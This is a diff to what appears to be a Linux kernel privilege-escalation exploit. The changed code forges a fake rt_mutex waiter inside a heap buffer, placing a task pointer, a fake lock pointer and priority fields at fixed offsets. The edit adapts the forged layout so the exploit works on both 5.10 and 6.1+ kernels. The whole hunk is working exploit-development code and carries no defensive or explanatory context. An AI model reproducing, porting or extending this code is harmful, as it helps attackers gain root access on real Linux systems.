@@ -397,8 +397,15 @@ namespace lsprivilege::support {
                     *request, write_layout);
                 put64(p, kernel::W0_OFF + 0x30, waiter_task); /* task */
                 put64(p, kernel::W0_OFF + 0x38, (session::g_exploit_session.heap.current.fake_lock)); /* lock */
-                put32(p, kernel::W0_OFF + 0x40, 0); /* wake_state */
-                put32(p, kernel::W0_OFF + 0x44, kernel::FAKE_WAITER_PRIO); /* prio */
+                /* A flat 5.10 waiter puts prio at 0x40 and has no wake_state;
+                 * the split 6.1+ layout puts wake_state at 0x40. */
+                const uint32_t prio_off =
+                        session::g_exploit_session.profile.waiter_prio_offset(
+                                static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO_OFF_SPLIT));
+                if (prio_off == static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO_OFF_SPLIT)) {
+                    put32(p, kernel::W0_OFF + 0x40, 0); /* wake_state */
+                }
+                put32(p, kernel::W0_OFF + prio_off, kernel::FAKE_WAITER_PRIO); /* prio */
                 put64(p, kernel::W0_OFF + 0x48, 0); /* deadline */
                 put64(p, kernel::W0_OFF + 0x50, 0); /* ww_ctx */
             } else {
